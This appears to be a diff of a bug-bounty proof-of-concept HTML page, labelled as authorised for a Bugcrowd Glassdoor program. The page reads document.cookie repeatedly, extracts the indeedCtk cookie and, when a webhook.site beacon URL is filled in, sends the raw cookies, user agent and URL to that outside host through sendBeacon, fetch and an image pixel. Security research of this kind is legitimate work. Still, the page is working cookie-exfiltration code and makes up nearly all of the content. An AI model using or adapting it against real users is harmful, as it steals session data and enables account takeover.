@@ -5,56 +5,66 @@
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>glassdoor cookie probe</title>
 <style>
-  body{font-family:monospace;background:#111;color:#0f0;padding:16px;word-break:break-all}
-  h1{font-size:16px;color:#fff} .box{border:1px solid #0f0;padding:12px;margin:8px 0}
-  .hit{color:#ff0;font-size:18px} .none{color:#888}
+  body{font-family:monospace;background:#111;color:#0f0;padding:14px;word-break:break-all;font-size:13px}
+  h1{font-size:15px;color:#fff} .box{border:1px solid #0a0;padding:10px;margin:8px 0}
+  .hit{color:#ff0;font-size:17px;font-weight:bold} .none{color:#888}
+  button{background:#0a0;color:#000;border:0;padding:10px 14px;font-size:14px;margin:4px 0}
+  #status{color:#fff}
 </style>
 </head>
 <body>
-<h1>Cookie probe (PoC autorizado — Bugcrowd glassdoor-ogbb)</h1>
-<div class="box">
-  <div>URL: <span id="u"></span></div>
-  <div>document.cookie bruto:</div>
-  <div id="raw" class="none">(lendo...)</div>
-</div>
-<div class="box">
-  <div>indeedCtk capturado:</div>
-  <div id="ctk" class="none">(aguardando)</div>
-</div>
-<div class="box">
-  <div>Beacon (opcional) status: <span id="beacon">—</span></div>
-</div>
+<h1>Cookie probe — PoC autorizado (Bugcrowd glassdoor-ogbb)</h1>
+<div class="box">URL: <span id="u"></span></div>
+<div class="box">User-Agent (confirma WebView do app): <div id="ua" class="none"></div></div>
+<div class="box">Tentativas de leitura: <span id="status">iniciando…</span></div>
+<div class="box">document.cookie: <div id="raw" class="none">(lendo…)</div></div>
+<div class="box">indeedCtk: <div id="ctk" class="none">(aguardando)</div></div>
+<button onclick="check(true)">RE-CHECAR AGORA</button>
+<button onclick="location.reload()">RECARREGAR PÁGINA</button>
+<div class="box">Beacon: <span id="beacon">—</span></div>
 <script>
-  // === CONFIG: cole aqui sua URL do webhook.site para receber o valor mesmo sem olhar a tela ===
-  var BEACON = ""; // ex: "https://webhook.site/SEU-UUID"  (deixe "" para não enviar)
+  // === CONFIG: cole sua URL do webhook.site para registrar fora da tela (opcional) ===
+  var BEACON = ""; // ex: "https://webhook.site/SEU-UUID"
 
   document.getElementById('u').textContent = location.href;
-  var raw = document.cookie || "";
-  var rawEl = document.getElementById('raw');
-  rawEl.textContent = raw || "(vazio)";
-  rawEl.className = raw ? "" : "none";
+  document.getElementById('ua').textContent = navigator.userAgent;
 
-  // extrai indeedCtk
-  var m = /(?:^|;\s*)indeedCtk=([^;]+)/.exec(raw);
-  var ctkEl = document.getElementById('ctk');
-  if (m) {
-    ctkEl.textContent = decodeURIComponent(m[1]);
-    ctkEl.className = "hit";
-    document.title = "LEAK indeedCtk";
-  } else {
-    ctkEl.textContent = "(não presente neste contexto)";
+  var lastSeen = "";
+  var tries = 0, maxTries = 150; // ~30s a cada 200ms
+
+  function send(raw){
+    if(!BEACON) return;
+    var q = "?leak="+encodeURIComponent(raw)+"&ua="+encodeURIComponent(navigator.userAgent)+"&href="+encodeURIComponent(location.href);
+    try{ if(navigator.sendBeacon) navigator.sendBeacon(BEACON+q); }catch(e){}
+    try{ fetch(BEACON+q,{mode:"no-cors"}); }catch(e){}
+    try{ new Image().src = BEACON+"/px"+q; }catch(e){}
+    document.getElementById('beacon').textContent = "enviado ("+new Date().toLocaleTimeString()+")";
   }
 
-  // beacon opcional: manda o cookie para o webhook.site para registro fora da tela
-  if (BEACON) {
-    try {
-      fetch(BEACON + "?leak=" + encodeURIComponent(raw) + "&href=" + encodeURIComponent(location.href),
-            {mode:"no-cors"});
-      // também via imagem (fallback)
-      new Image().src = BEACON + "/px?c=" + encodeURIComponent(raw);
-      document.getElementById('beacon').textContent = "enviado";
-    } catch(e){ document.getElementById('beacon').textContent = "falhou: "+e; }
+  function check(manual){
+    var raw = document.cookie || "";
+    document.getElementById('status').textContent = "tentativa "+tries+"/"+maxTries+(manual?" (manual)":"");
+    var rawEl = document.getElementById('raw');
+    rawEl.textContent = raw || "(vazio)";
+    rawEl.className = raw ? "" : "none";
+    var m = /(?:^|;\s*)indeedCtk=([^;]+)/.exec(raw);
+    var ctkEl = document.getElementById('ctk');
+    if(m){
+      ctkEl.textContent = decodeURIComponent(m[1]);
+      ctkEl.className = "hit";
+      document.title = "LEAK indeedCtk";
+    } else if(!m && ctkEl.className!=="hit"){
+      ctkEl.textContent = raw ? "(cookies presentes, mas sem indeedCtk)" : "(nenhum cookie neste host)";
+    }
+    if(raw && raw!==lastSeen){ lastSeen = raw; send(raw); }  // beacon em qualquer mudança
   }
+
+  check(false);
+  var iv = setInterval(function(){
+    tries++;
+    check(false);
+    if(tries>=maxTries) clearInterval(iv);
+  },200);
 </script>
 </body>
 </html>
